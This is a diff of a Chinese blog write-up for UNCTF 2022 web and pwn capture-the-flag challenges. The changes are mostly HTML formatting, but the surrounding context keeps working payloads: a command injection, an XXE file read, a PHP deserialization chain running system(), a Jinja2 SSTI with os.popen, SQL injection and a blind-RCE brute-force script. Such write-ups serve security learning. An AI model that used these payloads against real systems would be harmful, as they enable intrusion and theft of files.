@@ -57,17 +57,17 @@ flag get√</p>
 于是搜索 hint
 发现指向 admin_unctf.php
 看源码发现注释</p>
-<p><img src="/img/f022e3b2ba594d11a8788b28d647e89b-1689254291068-205.webp" alt="在这里插入图片描述">
+<p><img src="/img/f022e3b2ba594d11a8788b28d647e89b-1689254291068-205.webp" alt="在这里插入图片描述" referrerpolicy="no-referrer" loading="lazy" decoding="async">
 再抓包，发现 hint2
 get 用户名密码 unctf2022
 审源码
 注入点为 cookie 的 rce
 <code>cmd=127.0.0.1|cat /flag</code>
-<img src="/img/c56f238952a449e09ee455c2a5c36ee2-1689254293564-208.webp" alt="在这里插入图片描述">
+<img src="/img/c56f238952a449e09ee455c2a5c36ee2-1689254293564-208.webp" alt="在这里插入图片描述" referrerpolicy="no-referrer" loading="lazy" decoding="async">
 得到个网址
 指向 B 站用户界面，flag 出现在个签里</p>
 <h3 id="babyphp-中国人民公安大学">babyphp-中国人民公安大学</h3>
-<p><img src="/img/889ebd74b3a446889c7c782732b3d014-1689254295621-211.webp" alt="在这里插入图片描述">
+<p><img src="/img/889ebd74b3a446889c7c782732b3d014-1689254295621-211.webp" alt="在这里插入图片描述" referrerpolicy="no-referrer" loading="lazy" decoding="async">
 先是弱类型 0e1 直接过
 的二个弱类型比较 sha1 值
 拿出收集的 sha1 值为 0exxxx 的字符组个 payload post 上去：
@@ -87,17 +87,17 @@ print env 出了
 把代码缩起来方便看
 发现 999（5149 行）在 120 里面定义
 往前找 new 的 r 发现定位到 146（5104）</p>
-<p><img src="/img/c74f444604ae4fe8a7acdb0fda5814b0-1689254298285-214.webp" alt="在这里插入图片描述">
+<p><img src="/img/c74f444604ae4fe8a7acdb0fda5814b0-1689254298285-214.webp" alt="在这里插入图片描述" referrerpolicy="no-referrer" loading="lazy" decoding="async">
 去看 146
 发现个 life 和 maxlife
 选择 maxlife 下手
 先下个断点
-<img src="/img/14c1f5e2231a4a94842e6dfacb554121-1689254300169-217.webp" alt="在这里插入图片描述">
+<img src="/img/14c1f5e2231a4a94842e6dfacb554121-1689254300169-217.webp" alt="在这里插入图片描述" referrerpolicy="no-referrer" loading="lazy" decoding="async">
 运行后调用来生成各个属性，一开始给的是 10 即自己的血量
 再继续运行直到 t=999
 再修改右侧作用域里的 t 为 0
 继续运行 flag 弹出
-<img src="/img/a9fd35417ddc4086b8780cc0e0c359a2-1689254301778-220.webp" alt="在这里插入图片描述"></p>
+<img src="/img/a9fd35417ddc4086b8780cc0e0c359a2-1689254301778-220.webp" alt="在这里插入图片描述" referrerpolicy="no-referrer" loading="lazy" decoding="async"></p>
 <h3 id="给你一刀-西南科技大学">给你一刀-西南科技大学</h3>
 <p>放个 tp5.0 的页面在主页
 指向性太明显了
@@ -110,7 +110,7 @@ print env 出了
 <h3 id="听说-php-有一个-xxe-西南科技大学">听说 php 有一个 xxe-西南科技大学</h3>
 <p>拿出 xxe 最简单的 payload(做 buuctf 某 xxe 题时 payload 留的）
 用 raw 格式发包</p>
-<div class="code-block-wrapper" data-lang="XML" data-pagefind-ignore="all"><div class="code-toolbar"><div class="code-toolbar-left"><button type="button" class="code-collapse-btn" aria-label="折叠或展开代码块" title="折叠 / 展开">▾</button><span class="code-lang-label">XML</span></div><button type="button" class="code-copy-btn" aria-label="复制代码" title="复制代码">复制</button></div><div class="code-body"><pre class="astro-code github-dark" style="background-color:#24292e;color:#e1e4e8; overflow-x: auto;" tabindex="0" data-language="xml" data-pagefind-ignore="all"><code><span class="line"><span style="color:#E1E4E8">&#x3C;?</span><span style="color:#85E89D">xml</span><span style="color:#B392F0"> version</span><span style="color:#E1E4E8">=</span><span style="color:#9ECBFF">"1.0"</span><span style="color:#B392F0"> encoding</span><span style="color:#E1E4E8">=</span><span style="color:#9ECBFF">"UTF-8"</span><span style="color:#E1E4E8">?></span></span>
+<div class="code-block-wrapper" data-lang="XML" data-pagefind-ignore="all"><div class="code-toolbar"><div class="code-toolbar-left"><span class="code-mac-dots" aria-hidden="true"><i class="dot-red"></i><i class="dot-yellow"></i><i class="dot-green"></i></span><span class="code-lang-label">XML</span></div><div class="code-toolbar-right"><button type="button" class="code-copy-btn" aria-label="复制代码" title="复制代码"><svg class="icon-copy" viewBox="0 0 24 24" width="14" height="14" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"></rect><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"></path></svg><svg class="icon-check" viewBox="0 0 24 24" width="14" height="14" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M20 6 9 17l-5-5"></path></svg><span class="code-copy-label">复制</span></button><button type="button" class="code-collapse-btn" aria-label="折叠或展开代码块" title="折叠 / 展开"><svg class="icon-chevron" viewBox="0 0 24 24" width="14" height="14" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="m6 9 6 6 6-6"></path></svg></button></div></div><div class="code-body"><pre class="astro-code github-dark" style="background-color:#24292e;color:#e1e4e8; overflow-x: auto;" tabindex="0" data-language="xml" data-pagefind-ignore="all"><code><span class="line"><span style="color:#E1E4E8">&#x3C;?</span><span style="color:#85E89D">xml</span><span style="color:#B392F0"> version</span><span style="color:#E1E4E8">=</span><span style="color:#9ECBFF">"1.0"</span><span style="color:#B392F0"> encoding</span><span style="color:#E1E4E8">=</span><span style="color:#9ECBFF">"UTF-8"</span><span style="color:#E1E4E8">?></span></span>
 <span class="line"><span style="color:#E1E4E8">&#x3C;!</span><span style="color:#F97583">DOCTYPE</span><span style="color:#79B8FF"> root</span><span style="color:#E1E4E8">[</span></span>
 <span class="line"><span style="color:#E1E4E8">&#x3C;!</span><span style="color:#F97583">ENTITY</span><span style="color:#79B8FF"> flag</span><span style="color:#F97583"> SYSTEM </span><span style="color:#9ECBFF">"file:///flag"</span><span style="color:#E1E4E8">></span></span>
 <span class="line"><span style="color:#E1E4E8">]></span></span>
@@ -118,7 +118,7 @@ print env 出了
 <span class="line"><span style="color:#E1E4E8">&#x3C;</span><span style="color:#85E89D">username</span><span style="color:#E1E4E8">></span><span style="color:#79B8FF">&#x26;flag;</span><span style="color:#E1E4E8">&#x3C;/</span><span style="color:#85E89D">username</span><span style="color:#E1E4E8">></span></span>
 <span class="line"><span style="color:#E1E4E8">&#x3C;</span><span style="color:#85E89D">password</span><span style="color:#E1E4E8">>2333&#x3C;/</span><span style="color:#85E89D">password</span><span style="color:#E1E4E8">></span></span>
 <span class="line"><span style="color:#E1E4E8">&#x3C;/</span><span style="color:#85E89D">root</span><span style="color:#E1E4E8">></span></span></code></pre></div></div>
-<p><img src="/img/143da1796e334dbd95a07e96082c52fd-1689254304521-223.webp" alt="在这里插入图片描述"></p>
+<p><img src="/img/143da1796e334dbd95a07e96082c52fd-1689254304521-223.webp" alt="在这里插入图片描述" referrerpolicy="no-referrer" loading="lazy" decoding="async"></p>
 <h3 id="快乐三消-河南理工大学">快乐三消-河南理工大学</h3>
 <p>做 ctfshow 的黑盒题做多了这种题就好说了
 先扫目录扫到 admin 和.git
@@ -133,7 +133,7 @@ githack 直接 down 下来
 跑 admin 下发现个 login.php.bak
 有注释 admin/unctf
 进入后台
-<img src="/img/7dc621151ff14881b0cb946299cc1d6a-1689254306895-226.webp" alt="在这里插入图片描述"></p>
+<img src="/img/7dc621151ff14881b0cb946299cc1d6a-1689254306895-226.webp" alt="在这里插入图片描述" referrerpolicy="no-referrer" loading="lazy" decoding="async"></p>
 <p>本来又想 upload 的时候
 直觉告诉我应该不是
 转去看源码
@@ -152,7 +152,7 @@ fi 应该是 file 吧
 出题师傅 tql</p>
 <h3 id="ezunseri-西华大学">ezunseri-西华大学</h3>
 <p>destruct->get->toString->invoke->绕过 wakeup</p>
-<div class="code-block-wrapper" data-lang="PHP" data-pagefind-ignore="all"><div class="code-toolbar"><div class="code-toolbar-left"><button type="button" class="code-collapse-btn" aria-label="折叠或展开代码块" title="折叠 / 展开">▾</button><span class="code-lang-label">PHP</span></div><button type="button" class="code-copy-btn" aria-label="复制代码" title="复制代码">复制</button></div><div class="code-body"><pre class="astro-code github-dark" style="background-color:#24292e;color:#e1e4e8; overflow-x: auto;" tabindex="0" data-language="php" data-pagefind-ignore="all"><code><span class="line"><span style="color:#F97583">&#x3C;?</span><span style="color:#79B8FF">php</span></span>
+<div class="code-block-wrapper" data-lang="PHP" data-pagefind-ignore="all"><div class="code-toolbar"><div class="code-toolbar-left"><span class="code-mac-dots" aria-hidden="true"><i class="dot-red"></i><i class="dot-yellow"></i><i class="dot-green"></i></span><span class="code-lang-label">PHP</span></div><div class="code-toolbar-right"><button type="button" class="code-copy-btn" aria-label="复制代码" title="复制代码"><svg class="icon-copy" viewBox="0 0 24 24" width="14" height="14" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"></rect><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"></path></svg><svg class="icon-check" viewBox="0 0 24 24" width="14" height="14" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M20 6 9 17l-5-5"></path></svg><span class="code-copy-label">复制</span></button><button type="button" class="code-collapse-btn" aria-label="折叠或展开代码块" title="折叠 / 展开"><svg class="icon-chevron" viewBox="0 0 24 24" width="14" height="14" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="m6 9 6 6 6-6"></path></svg></button></div></div><div class="code-body"><pre class="astro-code github-dark" style="background-color:#24292e;color:#e1e4e8; overflow-x: auto;" tabindex="0" data-language="php" data-pagefind-ignore="all"><code><span class="line"><span style="color:#F97583">&#x3C;?</span><span style="color:#79B8FF">php</span></span>
 <span class="line"><span style="color:#F97583">class</span><span style="color:#B392F0"> Exec</span></span>
 <span class="line"><span style="color:#E1E4E8">{</span></span>
 <span class="line"><span style="color:#F97583">    public</span><span style="color:#E1E4E8"> $content;</span></span>
@@ -223,7 +223,7 @@ fi 应该是 file 吧
 绕过 wakeup
 <code>O:5:"Login":3:{s:4:"name";N;s:4:"code";s:9:"3.1415926";s:3:"key";O:4:"Exec":1:{s:7:"content";O:4:"Test":2:{s:4:"test";O:4:"Exec":2:{s:7:"content";s:19:"system('cat /fl*');";}s:3:"key";N;}}}</code></p>
 <h3 id="poppop-中国人民公安大学">poppop-中国人民公安大学</h3>
-<div class="code-block-wrapper" data-lang="PHP" data-pagefind-ignore="all"><div class="code-toolbar"><div class="code-toolbar-left"><button type="button" class="code-collapse-btn" aria-label="折叠或展开代码块" title="折叠 / 展开">▾</button><span class="code-lang-label">PHP</span></div><button type="button" class="code-copy-btn" aria-label="复制代码" title="复制代码">复制</button></div><div class="code-body"><pre class="astro-code github-dark" style="background-color:#24292e;color:#e1e4e8; overflow-x: auto;" tabindex="0" data-language="php" data-pagefind-ignore="all"><code><span class="line"><span style="color:#F97583">&#x3C;?</span><span style="color:#79B8FF">php</span></span>
+<div class="code-block-wrapper" data-lang="PHP" data-pagefind-ignore="all"><div class="code-toolbar"><div class="code-toolbar-left"><span class="code-mac-dots" aria-hidden="true"><i class="dot-red"></i><i class="dot-yellow"></i><i class="dot-green"></i></span><span class="code-lang-label">PHP</span></div><div class="code-toolbar-right"><button type="button" class="code-copy-btn" aria-label="复制代码" title="复制代码"><svg class="icon-copy" viewBox="0 0 24 24" width="14" height="14" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"></rect><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"></path></svg><svg class="icon-check" viewBox="0 0 24 24" width="14" height="14" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M20 6 9 17l-5-5"></path></svg><span class="code-copy-label">复制</span></button><button type="button" class="code-collapse-btn" aria-label="折叠或展开代码块" title="折叠 / 展开"><svg class="icon-chevron" viewBox="0 0 24 24" width="14" height="14" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="m6 9 6 6 6-6"></path></svg></button></div></div><div class="code-body"><pre class="astro-code github-dark" style="background-color:#24292e;color:#e1e4e8; overflow-x: auto;" tabindex="0" data-language="php" data-pagefind-ignore="all"><code><span class="line"><span style="color:#F97583">&#x3C;?</span><span style="color:#79B8FF">php</span></span>
 <span class="line"><span style="color:#F97583">class</span><span style="color:#B392F0"> A</span></span>
 <span class="line"><span style="color:#E1E4E8">{</span></span>
 <span class="line"><span style="color:#F97583">    public</span><span style="color:#E1E4E8"> $code </span><span style="color:#F97583">=</span><span style="color:#9ECBFF"> "phpinfo();"</span><span style="color:#E1E4E8">;</span></span>
@@ -271,8 +271,8 @@ fi 应该是 file 吧
 <p>ps：感觉见过类似的题好像是 ctfshow？</p>
 </blockquote>
 <p>json 格式传</p>
-<div class="code-block-wrapper" data-lang="JS" data-pagefind-ignore="all"><div class="code-toolbar"><div class="code-toolbar-left"><button type="button" class="code-collapse-btn" aria-label="折叠或展开代码块" title="折叠 / 展开">▾</button><span class="code-lang-label">JS</span></div><button type="button" class="code-copy-btn" aria-label="复制代码" title="复制代码">复制</button></div><div class="code-body"><pre class="astro-code github-dark" style="background-color:#24292e;color:#e1e4e8; overflow-x: auto;" tabindex="0" data-language="js" data-pagefind-ignore="all"><code><span class="line"><span style="color:#E1E4E8">{</span><span style="color:#9ECBFF">"__proto__"</span><span style="color:#E1E4E8">:{</span><span style="color:#9ECBFF">"id"</span><span style="color:#E1E4E8">:</span><span style="color:#9ECBFF">"unctf"</span><span style="color:#E1E4E8">}}</span></span></code></pre></div></div>
-<p><img src="/img/36c51123eb204808b36a03f5bc284255-1689254311795-229.webp" alt="在这里插入图片描述"></p>
+<div class="code-block-wrapper" data-lang="JavaScript" data-pagefind-ignore="all"><div class="code-toolbar"><div class="code-toolbar-left"><span class="code-mac-dots" aria-hidden="true"><i class="dot-red"></i><i class="dot-yellow"></i><i class="dot-green"></i></span><span class="code-lang-label">JavaScript</span></div><div class="code-toolbar-right"><button type="button" class="code-copy-btn" aria-label="复制代码" title="复制代码"><svg class="icon-copy" viewBox="0 0 24 24" width="14" height="14" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"></rect><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"></path></svg><svg class="icon-check" viewBox="0 0 24 24" width="14" height="14" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M20 6 9 17l-5-5"></path></svg><span class="code-copy-label">复制</span></button><button type="button" class="code-collapse-btn" aria-label="折叠或展开代码块" title="折叠 / 展开"><svg class="icon-chevron" viewBox="0 0 24 24" width="14" height="14" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="m6 9 6 6 6-6"></path></svg></button></div></div><div class="code-body"><pre class="astro-code github-dark" style="background-color:#24292e;color:#e1e4e8; overflow-x: auto;" tabindex="0" data-language="js" data-pagefind-ignore="all"><code><span class="line"><span style="color:#E1E4E8">{</span><span style="color:#9ECBFF">"__proto__"</span><span style="color:#E1E4E8">:{</span><span style="color:#9ECBFF">"id"</span><span style="color:#E1E4E8">:</span><span style="color:#9ECBFF">"unctf"</span><span style="color:#E1E4E8">}}</span></span></code></pre></div></div>
+<p><img src="/img/36c51123eb204808b36a03f5bc284255-1689254311795-229.webp" alt="在这里插入图片描述" referrerpolicy="no-referrer" loading="lazy" decoding="async"></p>
 <h3 id="easy-ssti-金陵科技学院">easy ssti-金陵科技学院</h3>
 <p>jinjia2
 ssti 常用 payload 随便上一个
@@ -281,25 +281,25 @@ ssti 常用 payload 随便上一个
 都不行
 class 查的很严啊
 别骂了别骂了
-<img src="/img/eb71256a4e5a4552ac2cf3cb8db1b470-1689254313611-232.webp" alt="在这里插入图片描述"></p>
+<img src="/img/eb71256a4e5a4552ac2cf3cb8db1b470-1689254313611-232.webp" alt="在这里插入图片描述" referrerpolicy="no-referrer" loading="lazy" decoding="async"></p>
 <p>换方法:
 <code>{{x.__init__.__globals__['__builtins__'].eval("__import__('os').popen('ls').read()")}}</code>
 成功输出
 改下 payload 读 flag.txt
 <span class="blog-psw" title="你知道的太多了">NM</span>
-<img src="/img/ff64b104d05f4653931010c509c859ed-1689254316387-235.webp" alt="在这里插入图片描述">
+<img src="/img/ff64b104d05f4653931010c509c859ed-1689254316387-235.webp" alt="在这里插入图片描述" referrerpolicy="no-referrer" loading="lazy" decoding="async">
 给你点祝福了你还骗我
 nnd
 想到这个比赛藏 flag 基本都在 env 里
 <span class="blog-psw" title="你知道的太多了">有无代打出题人服务</span>
 读 env
 成功
-<img src="/img/71a2f0f0d5834ec59d7d1e147c1edaa8-1689254317912-238.webp" alt="在这里插入图片描述"></p>
+<img src="/img/71a2f0f0d5834ec59d7d1e147c1edaa8-1689254317912-238.webp" alt="在这里插入图片描述" referrerpolicy="no-referrer" loading="lazy" decoding="async"></p>
 <h3 id="easy_rce-西南科技大学">easy_rce-西南科技大学</h3>
 <p>提示 rce 的布尔盲注
 发现<code>>&#x3C;</code>被过滤 不乐
 写脚本直接爆</p>
-<div class="code-block-wrapper" data-lang="PYTHON" data-pagefind-ignore="all"><div class="code-toolbar"><div class="code-toolbar-left"><button type="button" class="code-collapse-btn" aria-label="折叠或展开代码块" title="折叠 / 展开">▾</button><span class="code-lang-label">PYTHON</span></div><button type="button" class="code-copy-btn" aria-label="复制代码" title="复制代码">复制</button></div><div class="code-body"><pre class="astro-code github-dark" style="background-color:#24292e;color:#e1e4e8; overflow-x: auto;" tabindex="0" data-language="python" data-pagefind-ignore="all"><code><span class="line"><span style="color:#F97583">import</span><span style="color:#E1E4E8"> requests</span></span>
+<div class="code-block-wrapper" data-lang="Python" data-pagefind-ignore="all"><div class="code-toolbar"><div class="code-toolbar-left"><span class="code-mac-dots" aria-hidden="true"><i class="dot-red"></i><i class="dot-yellow"></i><i class="dot-green"></i></span><span class="code-lang-label">Python</span></div><div class="code-toolbar-right"><button type="button" class="code-copy-btn" aria-label="复制代码" title="复制代码"><svg class="icon-copy" viewBox="0 0 24 24" width="14" height="14" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"></rect><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"></path></svg><svg class="icon-check" viewBox="0 0 24 24" width="14" height="14" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M20 6 9 17l-5-5"></path></svg><span class="code-copy-label">复制</span></button><button type="button" class="code-collapse-btn" aria-label="折叠或展开代码块" title="折叠 / 展开"><svg class="icon-chevron" viewBox="0 0 24 24" width="14" height="14" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="m6 9 6 6 6-6"></path></svg></button></div></div><div class="code-body"><pre class="astro-code github-dark" style="background-color:#24292e;color:#e1e4e8; overflow-x: auto;" tabindex="0" data-language="python" data-pagefind-ignore="all"><code><span class="line"><span style="color:#F97583">import</span><span style="color:#E1E4E8"> requests</span></span>
 <span class="line"></span>
 <span class="line"><span style="color:#E1E4E8">charlist </span><span style="color:#F97583">=</span><span style="color:#9ECBFF"> 'abcdefghijklmnopqrstuvwxyz01234567890_-'</span></span>
 <span class="line"><span style="color:#E1E4E8">result </span><span style="color:#F97583">=</span><span style="color:#9ECBFF"> ''</span></span>
@@ -323,33 +323,33 @@ nnd
 发现程序监听等候在 game.js
 然后想到输入邀请码错误后返回 error
 在 game.js 搜索 error
-<img src="/img/545bbca2475a42b3b72959d1464860cf-1689254326354-247.webp" alt="在这里插入图片描述">
+<img src="/img/545bbca2475a42b3b72959d1464860cf-1689254326354-247.webp" alt="在这里插入图片描述" referrerpolicy="no-referrer" loading="lazy" decoding="async">
 然后一直往上查到 checkInvited()
 仔细阅读后发现
 加密方式在这里
 分奇偶数进行两种异或
-<img src="/img/f6db654f9fd24e0a8f9d7177218d09cd-1689254324923-244.webp" alt="在这里插入图片描述">
+<img src="/img/f6db654f9fd24e0a8f9d7177218d09cd-1689254324923-244.webp" alt="在这里插入图片描述" referrerpolicy="no-referrer" loading="lazy" decoding="async">
 由于环境中<kbd class="blog-kbd">F12</kbd>自动卡在 debuger
 所以只能 down 到本地运行
-<img src="/img/7cf6aebbd3aa48cfbd58f89380aae553-1689254321982-241.webp" alt="在这里插入图片描述">
+<img src="/img/7cf6aebbd3aa48cfbd58f89380aae553-1689254321982-241.webp" alt="在这里插入图片描述" referrerpolicy="no-referrer" loading="lazy" decoding="async">
 本地起了个环境
 删掉 game.js 的第一行
 使得可以本地调试
 由于需要得到这几组数据
-<img src="/img/868021b559614f9bb45683b3b8f839bb-1689254335939-250.webp" alt="在这里插入图片描述">
+<img src="/img/868021b559614f9bb45683b3b8f839bb-1689254335939-250.webp" alt="在这里插入图片描述" referrerpolicy="no-referrer" loading="lazy" decoding="async">
 需要转成正常 10 进制
 尝试打个断点
 看下数据
 可以在 debug 中
-<img src="/img/77a856ed81444f239edbbd7e8ca93092-1689254337582-253.webp" alt="在这里插入图片描述">
+<img src="/img/77a856ed81444f239edbbd7e8ca93092-1689254337582-253.webp" alt="在这里插入图片描述" referrerpolicy="no-referrer" loading="lazy" decoding="async">
 点击 buf 后面的跳转到内存检查器
 16 转 10 后得到正常数据
-<img src="/img/1ba2094dffba4102996b6b4886d139f8-1689254339471-256.webp" alt="在这里插入图片描述">
+<img src="/img/1ba2094dffba4102996b6b4886d139f8-1689254339471-256.webp" alt="在这里插入图片描述" referrerpolicy="no-referrer" loading="lazy" decoding="async">
 写脚本逆回去
 由于偶数列与 invite 的 i+1 相关即 invite 的奇数项
 所以需要先将 invite 的奇数项全部生成
 先把奇数项逆回去</p>
-<div class="code-block-wrapper" data-lang="PYTHON" data-pagefind-ignore="all"><div class="code-toolbar"><div class="code-toolbar-left"><button type="button" class="code-collapse-btn" aria-label="折叠或展开代码块" title="折叠 / 展开">▾</button><span class="code-lang-label">PYTHON</span></div><button type="button" class="code-copy-btn" aria-label="复制代码" title="复制代码">复制</button></div><div class="code-body"><pre class="astro-code github-dark" style="background-color:#24292e;color:#e1e4e8; overflow-x: auto;" tabindex="0" data-language="python" data-pagefind-ignore="all"><code><span class="line"><span style="color:#E1E4E8">view </span><span style="color:#F97583">=</span><span style="color:#E1E4E8"> [</span></span>
+<div class="code-block-wrapper" data-lang="Python" data-pagefind-ignore="all"><div class="code-toolbar"><div class="code-toolbar-left"><span class="code-mac-dots" aria-hidden="true"><i class="dot-red"></i><i class="dot-yellow"></i><i class="dot-green"></i></span><span class="code-lang-label">Python</span></div><div class="code-toolbar-right"><button type="button" class="code-copy-btn" aria-label="复制代码" title="复制代码"><svg class="icon-copy" viewBox="0 0 24 24" width="14" height="14" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"></rect><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"></path></svg><svg class="icon-check" viewBox="0 0 24 24" width="14" height="14" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M20 6 9 17l-5-5"></path></svg><span class="code-copy-label">复制</span></button><button type="button" class="code-collapse-btn" aria-label="折叠或展开代码块" title="折叠 / 展开"><svg class="icon-chevron" viewBox="0 0 24 24" width="14" height="14" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="m6 9 6 6 6-6"></path></svg></button></div></div><div class="code-body"><pre class="astro-code github-dark" style="background-color:#24292e;color:#e1e4e8; overflow-x: auto;" tabindex="0" data-language="python" data-pagefind-ignore="all"><code><span class="line"><span style="color:#E1E4E8">view </span><span style="color:#F97583">=</span><span style="color:#E1E4E8"> [</span></span>
 <span class="line"><span style="color:#79B8FF">    68</span><span style="color:#E1E4E8">, </span><span style="color:#79B8FF">51</span><span style="color:#E1E4E8">, </span><span style="color:#79B8FF">15</span><span style="color:#E1E4E8">, </span><span style="color:#79B8FF">80</span><span style="color:#E1E4E8">, </span><span style="color:#79B8FF">93</span><span style="color:#E1E4E8">, </span><span style="color:#79B8FF">14</span><span style="color:#E1E4E8">, </span><span style="color:#79B8FF">58</span><span style="color:#E1E4E8">, </span><span style="color:#79B8FF">50</span><span style="color:#E1E4E8">, </span><span style="color:#79B8FF">88</span><span style="color:#E1E4E8">, </span><span style="color:#79B8FF">48</span><span style="color:#E1E4E8">, </span><span style="color:#79B8FF">42</span><span style="color:#E1E4E8">, </span><span style="color:#79B8FF">26</span><span style="color:#E1E4E8">, </span><span style="color:#79B8FF">13</span><span style="color:#E1E4E8">, </span><span style="color:#79B8FF">22</span><span style="color:#E1E4E8">, </span><span style="color:#79B8FF">18</span><span style="color:#E1E4E8">, </span><span style="color:#79B8FF">5</span><span style="color:#E1E4E8">, </span><span style="color:#79B8FF">2</span><span style="color:#E1E4E8">, </span><span style="color:#79B8FF">86</span><span style="color:#E1E4E8">, </span><span style="color:#79B8FF">0</span><span style="color:#E1E4E8">, </span><span style="color:#79B8FF">2</span><span style="color:#E1E4E8">,</span></span>
 <span class="line"><span style="color:#79B8FF">    0</span><span style="color:#E1E4E8">, </span><span style="color:#79B8FF">19</span><span style="color:#E1E4E8">, </span><span style="color:#79B8FF">0</span><span style="color:#E1E4E8">, </span><span style="color:#79B8FF">0</span></span>
 <span class="line"><span style="color:#E1E4E8">]</span></span>
@@ -380,7 +380,7 @@ nnd
 不过那估计就不是 web 题了 乐
 本来这题就是个密码学题 不乐</p>
 </blockquote>
-<p><img src="/img/33495e06082f49a2ad47f3007402d69b-1689254341777-259.webp" alt="在这里插入图片描述"></p>
+<p><img src="/img/33495e06082f49a2ad47f3007402d69b-1689254341777-259.webp" alt="在这里插入图片描述" referrerpolicy="no-referrer" loading="lazy" decoding="async"></p>
 <h3 id="随便注-云南警官学院">随便注-云南警官学院</h3>
 <p>过滤了 or and select use（是 use 不是 user？怪哦）双写可绕过
 尝试了几下没啥手感
@@ -405,7 +405,7 @@ sqlmap <code>--os-shell</code>没成功？
 于是放弃该方法
 转向逻辑性漏洞
 最后发现 index.php 里
-<img src="https://img-blog.csdnimg.cn/636d3201710f4936b161de363b53c5c4.png" alt="在这里插入图片描述">
+<img src="https://img-blog.csdnimg.cn/636d3201710f4936b161de363b53c5c4.png" alt="在这里插入图片描述" referrerpolicy="no-referrer" loading="lazy" decoding="async">
 qxxx 都没有经过 addslashes_deep 过滤直接 insert 进去了
 尝试从这里注进去
 由于本体的重点应该是使用 admin 用户去查询
@@ -416,19 +416,19 @@ qxxx 都没有经过 addslashes_deep 过滤直接 insert 进去了
 burp 截包将上面 payload 加在 post 的答案后面重发
 然后登出
 用 admin 登录
-<img src="/img/85e3f5fd661f44cf81edda69c26126ce-1689254344389-262.webp" alt="在这里插入图片描述"></p>
+<img src="/img/85e3f5fd661f44cf81edda69c26126ce-1689254344389-262.webp" alt="在这里插入图片描述" referrerpolicy="no-referrer" loading="lazy" decoding="async"></p>
 <p>查询成绩
-<img src="/img/e2aaf17890c44f2587b36ea065e110e8-1689254345707-265.webp" alt="在这里插入图片描述"></p>
+<img src="/img/e2aaf17890c44f2587b36ea065e110e8-1689254345707-265.webp" alt="在这里插入图片描述" referrerpolicy="no-referrer" loading="lazy" decoding="async"></p>
 <p>这里查询任何一位存在的用户都可以 get flag</p>
 <h2 id="pwn">PWN</h2>
 <h3 id="welcomeunctf2022-云南警官学院">welcomeUNCTF2022-云南警官学院</h3>
-<p><img src="/img/e553ec18f9c84deeb0dc32119ac15c33-1689254347996-268.webp" alt="在这里插入图片描述"></p>
-<p><img src="/img/8872068fbc6d4af586f11283c1a8cfcf-1689254349823-271.webp" alt="在这里插入图片描述"></p>
+<p><img src="/img/e553ec18f9c84deeb0dc32119ac15c33-1689254347996-268.webp" alt="在这里插入图片描述" referrerpolicy="no-referrer" loading="lazy" decoding="async"></p>
+<p><img src="/img/8872068fbc6d4af586f11283c1a8cfcf-1689254349823-271.webp" alt="在这里插入图片描述" referrerpolicy="no-referrer" loading="lazy" decoding="async"></p>
 <h3 id="石头剪刀布-西华大学">石头剪刀布-西华大学</h3>
 <p>伪随机数
 伪代码中 seed=0xA
 然后 pwn</p>
-<div class="code-block-wrapper" data-lang="PYTHON" data-pagefind-ignore="all"><div class="code-toolbar"><div class="code-toolbar-left"><button type="button" class="code-collapse-btn" aria-label="折叠或展开代码块" title="折叠 / 展开">▾</button><span class="code-lang-label">PYTHON</span></div><button type="button" class="code-copy-btn" aria-label="复制代码" title="复制代码">复制</button></div><div class="code-body"><pre class="astro-code github-dark" style="background-color:#24292e;color:#e1e4e8; overflow-x: auto;" tabindex="0" data-language="python" data-pagefind-ignore="all"><code><span class="line"><span style="color:#F97583">from</span><span style="color:#E1E4E8"> pwn </span><span style="color:#F97583">import</span><span style="color:#F97583"> *</span></span>
